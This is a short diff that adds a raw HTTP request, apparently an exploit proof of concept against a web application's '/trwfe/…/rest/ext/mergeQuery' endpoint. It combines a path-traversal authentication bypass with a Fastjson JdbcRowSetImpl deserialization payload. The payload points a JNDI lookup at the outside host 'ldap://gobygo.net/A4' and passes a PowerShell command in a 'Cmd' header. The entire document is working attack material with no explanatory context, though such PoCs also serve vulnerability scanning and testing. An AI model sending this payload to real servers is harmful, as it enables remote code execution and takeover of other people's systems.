@@ -1,0 +1,22 @@
+POST /trwfe/login.jsp/../rest/ext/mergeQuery HTTP/1.1
+Host: 
+Content-Type: application/json
+Content-Length: 328
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.10 Safari/605.1.15
+Connection: close
+Cmd: powershell 
+Accept-Encoding: gzip
+
+[
+    {
+        "requestType": "trusteeMsg",
+        "requestBody": {
+            "userId": {
+                "@type": "com.sun.rowset.JdbcRowSetImpl",
+                "dataSourceName": "ldap://gobygo.net/A4",
+                "autoCommit": true
+            },
+            "createTime": "2023-01-01"
+        }
+    }
+]
